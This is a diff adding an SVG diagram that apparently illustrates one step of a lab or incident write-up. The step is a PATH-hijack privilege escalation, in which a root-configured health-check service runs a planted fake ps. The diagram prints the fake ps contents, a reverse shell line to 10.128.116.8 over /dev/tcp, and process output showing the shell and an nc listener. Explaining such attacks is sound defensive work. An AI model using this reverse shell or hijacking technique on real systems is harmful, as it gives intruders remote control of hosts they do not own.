@@ -1,0 +1,82 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1000 730" width="1000" height="730" role="img" aria-label="The service unit and script, three folders searched in order where the first holds the fake ps, and the file before and after">
+<defs>
+<linearGradient id="bg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#0b0a1f"/><stop offset="1" stop-color="#1b1546"/></linearGradient>
+<pattern id="dots" width="26" height="26" patternUnits="userSpaceOnUse"><circle cx="2" cy="2" r="1.2" fill="#ffffff" fill-opacity="0.07"/></pattern>
+<pattern id="hatch" width="8" height="8" patternUnits="userSpaceOnUse" patternTransform="rotate(45)"><rect width="8" height="8" fill="#5d5890" fill-opacity="0.10"/><line x1="0" y1="0" x2="0" y2="8" stroke="#5d5890" stroke-width="3" stroke-opacity="0.45"/></pattern>
+<clipPath id="all"><rect width="1000" height="730" rx="18"/></clipPath>
+<marker id="mg" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#ff3f9e"/></marker>
+<marker id="lm" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#c8ff3a"/></marker>
+<marker id="cy" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#38d8ff"/></marker>
+<marker id="mu" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#a59fc9"/></marker>
+</defs>
+<g clip-path="url(#all)">
+<rect width="1000" height="730" fill="url(#bg)"/><rect width="1000" height="730" fill="url(#dots)"/>
+<text x="40.0" y="50.0" font-family="'Segoe UI','Helvetica Neue',Arial,sans-serif" font-size="21" font-weight="800" fill="#efeaff" fill-opacity="1" text-anchor="start">HOP 3: THE FIRST FOLDER IN THE PATH DECIDES WHICH ps RUNS</text>
+<text x="40.0" y="76.0" font-family="'Segoe UI','Helvetica Neue',Arial,sans-serif" font-size="14.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">healthcheck calls ps without a full path, and its PATH starts in a folder dev_user owns</text>
+<rect x="40.0" y="96.0" width="440.0" height="182.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#c8ff3a" stroke-width="1.6" /><rect x="40.0" y="96.0" width="440.0" height="182.0" rx="12" fill="#c8ff3a" fill-opacity="0.05" />
+<text x="58.0" y="120.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">healthcheck.service + timer</text>
+<text x="58.0" y="148.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">[Service]</text>
+<text x="58.0" y="170.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">Type=simple</text>
+<text x="58.0" y="192.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">User=monitor_user</text>
+<text x="58.0" y="214.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="start">Environment=PATH=/opt/dev/bin:/usr/local/bin:/usr/bin</text>
+<text x="58.0" y="236.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">ExecStart=/usr/local/bin/healthcheck</text>
+<text x="58.0" y="258.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">[Timer]  OnBootSec=30  OnUnitActiveSec=60</text>
+<rect x="520.0" y="96.0" width="440.0" height="182.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#ffc23a" stroke-width="1.6" /><rect x="520.0" y="96.0" width="440.0" height="182.0" rx="12" fill="#ffc23a" fill-opacity="0.05" />
+<text x="538.0" y="120.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#ffc23a" fill-opacity="1" text-anchor="start">/usr/local/bin/healthcheck</text>
+<text x="538.0" y="150.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">#!/bin/bash</text>
+<text x="538.0" y="174.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">while true; do</text>
+<text x="538.0" y="198.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">  ps aux | grep -v grep</text>
+<text x="538.0" y="222.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">  sleep 5</text>
+<text x="538.0" y="246.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">done</text>
+<rect x="742.0" y="190.0" width="180.0" height="24.0" rx="12.0" fill="#ff3f9e" fill-opacity="1" /><text x="832.0" y="206.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11" font-weight="bold" fill="#0b0a1f" fill-opacity="1" text-anchor="middle">&lt;- no absolute path</text>
+<text x="40.0" y="316.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">WHERE THE SERVICE LOOKS FOR ps, LEFT TO RIGHT</text>
+<rect x="40.0" y="332.0" width="280.0" height="124.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#ff3f9e" stroke-width="2.2" />
+<circle cx="64.0" cy="358.0" r="13.0" fill="#ff3f9e" fill-opacity="1" stroke="#ff3f9e" stroke-width="1.6"/>
+<text x="64.0" y="363.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#0b0a1f" fill-opacity="1" text-anchor="middle">1</text>
+<text x="88.0" y="363.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="14" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">/opt/dev/bin</text>
+<text x="58.0" y="392.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="20" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="start">ps</text>
+<text x="58.0" y="414.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.8" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">-rwxrwxr-x  dev_user dev_user  55 B</text>
+<text x="58.0" y="432.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="start">FOUND FIRST: runs as monitor_user</text>
+<line x1="324.0" y1="394.0" x2="356.0" y2="394.0" stroke="#a59fc9" stroke-width="2" stroke-opacity="0.8" stroke-dasharray="5 4" stroke-linecap="round" marker-end="url(#mu)"/>
+<rect x="360.0" y="332.0" width="280.0" height="124.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#5d5890" stroke-width="1.2" />
+<rect x="360.0" y="332.0" width="280.0" height="124.0" rx="12" fill="url(#hatch)" fill-opacity="0.7" />
+<circle cx="384.0" cy="358.0" r="13.0" fill="#0b0a1f" fill-opacity="1" stroke="#5d5890" stroke-width="1.6"/>
+<text x="384.0" y="363.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#5d5890" fill-opacity="1" text-anchor="middle">2</text>
+<text x="408.0" y="363.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="14" font-weight="bold" fill="#a59fc9" fill-opacity="1" text-anchor="start">/usr/local/bin</text>
+<text x="378.0" y="400.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">holds healthcheck itself</text>
+<text x="378.0" y="420.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">never searched for ps</text>
+<line x1="644.0" y1="394.0" x2="676.0" y2="394.0" stroke="#a59fc9" stroke-width="2" stroke-opacity="0.8" stroke-dasharray="5 4" stroke-linecap="round" marker-end="url(#mu)"/>
+<rect x="680.0" y="332.0" width="280.0" height="124.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#5d5890" stroke-width="1.2" />
+<rect x="680.0" y="332.0" width="280.0" height="124.0" rx="12" fill="url(#hatch)" fill-opacity="0.7" />
+<circle cx="704.0" cy="358.0" r="13.0" fill="#0b0a1f" fill-opacity="1" stroke="#5d5890" stroke-width="1.6"/>
+<text x="704.0" y="363.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="13" font-weight="bold" fill="#5d5890" fill-opacity="1" text-anchor="middle">3</text>
+<text x="728.0" y="363.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="14" font-weight="bold" fill="#a59fc9" fill-opacity="1" text-anchor="start">/usr/bin</text>
+<text x="698.0" y="400.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">where the system ps would be</text>
+<text x="698.0" y="420.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">never reached</text>
+<text x="40.0" y="480.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.2" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">drwxr-xr-x dev_user dev_user /opt/dev/bin: dev_user owns it, so it may plant a file in the first folder of monitor_user's PATH</text>
+<rect x="40.0" y="504.0" width="440.0" height="182.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#8c7bff" stroke-width="1.6" /><rect x="40.0" y="504.0" width="440.0" height="182.0" rx="12" fill="#8c7bff" fill-opacity="0.05" />
+<text x="58.0" y="528.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#8c7bff" fill-opacity="1" text-anchor="start">THE FILE, BEFORE AND AFTER</text>
+<text x="58.0" y="554.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11" font-weight="bold" fill="#5d5890" fill-opacity="1" text-anchor="start">before</text>
+<text x="120.0" y="554.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">-rw-rw-r--  dev_user  62 B  Apr 26 2026</text>
+<text x="120.0" y="572.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="10.5" font-weight="normal" fill="#a59fc9" fill-opacity="1" text-anchor="start">not executable</text>
+<text x="58.0" y="600.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="start">after</text>
+<text x="120.0" y="600.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">-rwxrwxr-x  dev_user  55 B  Dec 15 15:12</text>
+<text x="120.0" y="622.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="bold" fill="#38d8ff" fill-opacity="1" text-anchor="start">#!/bin/bash</text>
+<text x="120.0" y="640.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="bold" fill="#38d8ff" fill-opacity="1" text-anchor="start">bash -i &gt;&amp; /dev/tcp/10.128.116.8/6666 0&gt;&amp;1</text>
+<text x="120.0" y="664.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="start">then  chmod +x /opt/dev/bin/ps</text>
+<rect x="520.0" y="504.0" width="440.0" height="182.0" rx="12" fill="#120f2e" fill-opacity="1" stroke="#c8ff3a" stroke-width="1.6" /><rect x="520.0" y="504.0" width="440.0" height="182.0" rx="12" fill="#c8ff3a" fill-opacity="0.05" />
+<text x="538.0" y="528.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="12" font-weight="bold" fill="#c8ff3a" fill-opacity="1" text-anchor="start">ps aux | grep monitor   (user: monitor+)</text>
+<text x="538.0" y="558.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#a59fc9" fill-opacity="1" text-anchor="start">602</text>
+<text x="584.0" y="558.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">/bin/bash /usr/local/bin/healthcheck</text>
+<text x="584.0" y="572.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="9.8" font-weight="normal" fill="#5d5890" fill-opacity="1" text-anchor="start">the service itself</text>
+<text x="538.0" y="588.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#ff3f9e" fill-opacity="1" text-anchor="start">2187</text>
+<text x="584.0" y="588.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">/bin/bash /opt/dev/bin/ps aux</text>
+<text x="584.0" y="602.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="9.8" font-weight="normal" fill="#5d5890" fill-opacity="1" text-anchor="start">the fake ps</text>
+<text x="538.0" y="618.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#a59fc9" fill-opacity="1" text-anchor="start">2189</text>
+<text x="584.0" y="618.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="bold" fill="#efeaff" fill-opacity="1" text-anchor="start">bash -i</text>
+<text x="584.0" y="632.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="9.8" font-weight="normal" fill="#5d5890" fill-opacity="1" text-anchor="start">the reverse shell</text>
+<text x="538.0" y="648.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.5" font-weight="bold" fill="#a59fc9" fill-opacity="1" text-anchor="start">2302</text>
+<text x="584.0" y="648.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="11.3" font-weight="normal" fill="#efeaff" fill-opacity="1" text-anchor="start">nc -lvnp 7777</text>
+<text x="584.0" y="662.0" font-family="Consolas,'SFMono-Regular','Courier New',monospace" font-size="9.8" font-weight="normal" fill="#5d5890" fill-opacity="1" text-anchor="start">a stray listener</text>
+</g>
+</svg>
